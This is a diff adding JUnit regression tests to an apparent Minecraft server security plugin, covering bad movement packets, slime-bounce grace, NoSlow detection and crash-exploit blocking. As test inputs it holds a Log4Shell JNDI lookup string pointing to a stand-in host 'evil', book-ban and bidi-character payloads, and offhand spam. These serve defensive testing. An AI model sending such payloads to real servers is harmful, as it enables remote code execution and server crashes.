@@ -457,4 +457,137 @@ class AuditFixesRegressionTest {
             guard.close();
         }
     }
+
+    @Test
+    void badPacketsAndSlimeGraceAndNoSlowWorkProperly() throws Exception {
+        try (var env = new TestServer()) {
+            when(env.modules.isEnabled(any())).thenReturn(true);
+            when(env.modules.getPenalty(any())).thenReturn(PenaltyAction.NOTIFY);
+
+            World world = mock(World.class);
+            Block air = mock(Block.class);
+            when(air.getType()).thenReturn(Material.AIR);
+            when(air.isLiquid()).thenReturn(false);
+            Block stone = mock(Block.class);
+            when(stone.getType()).thenReturn(Material.STONE);
+            when(stone.isLiquid()).thenReturn(false);
+            Block slime = mock(Block.class);
+            when(slime.getType()).thenReturn(Material.SLIME_BLOCK);
+            when(slime.isLiquid()).thenReturn(false);
+
+            AtomicLong now = new AtomicLong(200_000L);
+            var tracker = new ViolationTracker(env.security, AntiCheatConfig.defaults(), now::get);
+            var moveListener = new MovementAntiCheatListener(env.security, tracker, now::get);
+
+            // 1. BadPackets: NaN coordinate & |pitch| > 90° must be blocked and logged under EXPLOIT_CRASHER
+            Player badPlayer = env.player(UUID.randomUUID());
+            when(badPlayer.getGameMode()).thenReturn(GameMode.SURVIVAL);
+            when(badPlayer.getName()).thenReturn("BadPacketUser");
+            Player admin = env.player(UUID.randomUUID());
+            when(admin.isOp()).thenReturn(true);
+
+            Location safeFrom = new Location(world, 0, 64, 0, 0f, 0f);
+            PlayerMoveEvent nanMove = new PlayerMoveEvent(badPlayer, safeFrom, new Location(world, Double.NaN, 64, 0, 0f, 0f));
+            moveListener.onMove(nanMove);
+            assertEquals(0.0, nanMove.getTo().getX(), 0.001);
+
+            now.addAndGet(6000L);
+            PlayerMoveEvent pitchMove = new PlayerMoveEvent(badPlayer, safeFrom, new Location(world, 0.2, 64, 0, 0f, 120.0f));
+            moveListener.onMove(pitchMove);
+            assertEquals(0.0f, pitchMove.getTo().getPitch(), 0.001f);
+            verify(admin, atLeast(2)).sendMessage(any(net.kyori.adventure.text.Component.class));
+
+            // 2. Slime block bounce must grant grace and not trigger Fly/Step
+            when(world.getBlockAt(anyInt(), anyInt(), anyInt())).thenAnswer(inv -> {
+                int x = inv.getArgument(0);
+                int y = inv.getArgument(1);
+                if (x == 0 && y == 63) return slime;
+                return air;
+            });
+            Player bouncer = env.player(UUID.randomUUID());
+            when(bouncer.getGameMode()).thenReturn(GameMode.SURVIVAL);
+            moveListener.onMove(new PlayerMoveEvent(bouncer, new Location(world, 0, 65, 0), new Location(world, 0, 64, 0)));
+            for (int i = 0; i < 12; i++) {
+                now.addAndGet(50L);
+                moveListener.onMove(new PlayerMoveEvent(bouncer,
+                        new Location(world, 0, 64 + i * 0.8, 0),
+                        new Location(world, 0, 64 + (i + 1) * 0.8, 0)));
+            }
+            assertEquals(0, tracker.getViolationLevel(bouncer.getUniqueId(), DefenseModule.ANTI_FLY));
+            assertEquals(0, tracker.getViolationLevel(bouncer.getUniqueId(), DefenseModule.ANTI_STEP));
+
+            // 3. NoSlow: sprinting > 0.45/tick while hand raised >= 450ms for 6 ticks flags ANTI_SPEED
+            when(world.getBlockAt(anyInt(), anyInt(), anyInt())).thenAnswer(inv -> {
+                int y = inv.getArgument(1);
+                return y <= 63 ? stone : air;
+            });
+            Player noSlowUser = env.player(UUID.randomUUID());
+            when(noSlowUser.getGameMode()).thenReturn(GameMode.SURVIVAL);
+            when(noSlowUser.getWalkSpeed()).thenReturn(0.2f);
+            when(noSlowUser.isHandRaised()).thenReturn(true);
+            moveListener.onMove(new PlayerMoveEvent(noSlowUser, new Location(world, 0, 64, 0), new Location(world, 0.2, 64, 0)));
+            now.addAndGet(500L);
+            // Refresh lastMoveTimeMs after 500ms idle so lagFactor doesn't mask the first fast tick
+            moveListener.onMove(new PlayerMoveEvent(noSlowUser, new Location(world, 0.2, 64, 0), new Location(world, 0.3, 64, 0)));
+            for (int i = 1; i <= 6; i++) {
+                now.addAndGet(50L);
+                moveListener.onMove(new PlayerMoveEvent(noSlowUser,
+                        new Location(world, i * 0.45, 64, 0),
+                        new Location(world, (i + 1) * 0.45, 64, 0)));
+            }
+            assertTrue(tracker.getViolationLevel(noSlowUser.getUniqueId(), DefenseModule.ANTI_SPEED) >= 1);
+
+            moveListener.close();
+            tracker.close();
+        }
+    }
+
+    @Test
+    void exploitCrasherBlocksOffhandCommandsUtf8BooksAndSignBidi() throws Exception {
+        try (var env = new TestServer();
+             var exploit = new com.l7defense.listener.ExploitCrasherListener(env.security)) {
+            when(env.modules.isEnabled(DefenseModule.EXPLOIT_CRASHER)).thenReturn(true);
+            when(env.modules.getPenalty(DefenseModule.EXPLOIT_CRASHER)).thenReturn(PenaltyAction.NOTIFY);
+
+            Player player = env.player(UUID.randomUUID());
+            when(player.hasPermission("l7defense.admin")).thenReturn(false);
+            when(player.hasPermission("l7defense.bypass.anticheat")).thenReturn(false);
+
+            // 1. OffHand swap spam (> 20/s cancelled)
+            boolean cancelledSwap = false;
+            for (int i = 0; i < 25; i++) {
+                var swap = new org.bukkit.event.player.PlayerSwapHandItemsEvent(player, null, null);
+                exploit.onSwapHandItems(swap);
+                if (swap.isCancelled()) cancelledSwap = true;
+            }
+            assertTrue(cancelledSwap, "OffHand swap spam above 20/s must be cancelled");
+
+            // 2. WorldEdit //calc & Log4Shell JNDI commands cancelled
+            var calcCmd = new org.bukkit.event.player.PlayerCommandPreprocessEvent(player, "//calc 1+1", java.util.Set.of());
+            exploit.onCommandPreprocess(calcCmd);
+            assertTrue(calcCmd.isCancelled());
+
+            var jndiCmd = new org.bukkit.event.player.PlayerCommandPreprocessEvent(player, "/msg a ${jndi:ldap://evil/x}", java.util.Set.of());
+            exploit.onCommandPreprocess(jndiCmd);
+            assertTrue(jndiCmd.isCancelled());
+
+            // 3. UTF-8 multibyte Book Ban (> 2048 bytes per page even if < 2048 chars)
+            var bookMeta = mock(org.bukkit.inventory.meta.BookMeta.class);
+            when(bookMeta.hasPages()).thenReturn(true);
+            when(bookMeta.getPageCount()).thenReturn(1);
+            when(bookMeta.getPages()).thenReturn(List.of("가".repeat(800))); // 800 chars, 2400 UTF-8 bytes
+            var bookEvent = mock(org.bukkit.event.player.PlayerEditBookEvent.class);
+            when(bookEvent.getPlayer()).thenReturn(player);
+            when(bookEvent.getNewBookMeta()).thenReturn(bookMeta);
+            exploit.onBookEdit(bookEvent);
+            verify(bookEvent).setCancelled(true);
+
+            // 4. Sign RTL/Bidi control char blocked
+            var signEvent = mock(org.bukkit.event.block.SignChangeEvent.class);
+            when(signEvent.getPlayer()).thenReturn(player);
+            when(signEvent.getLines()).thenReturn(new String[]{"hello \u202E world", "", "", ""});
+            exploit.onSignChange(signEvent);
+            verify(signEvent).setCancelled(true);
+        }
+    }
 }
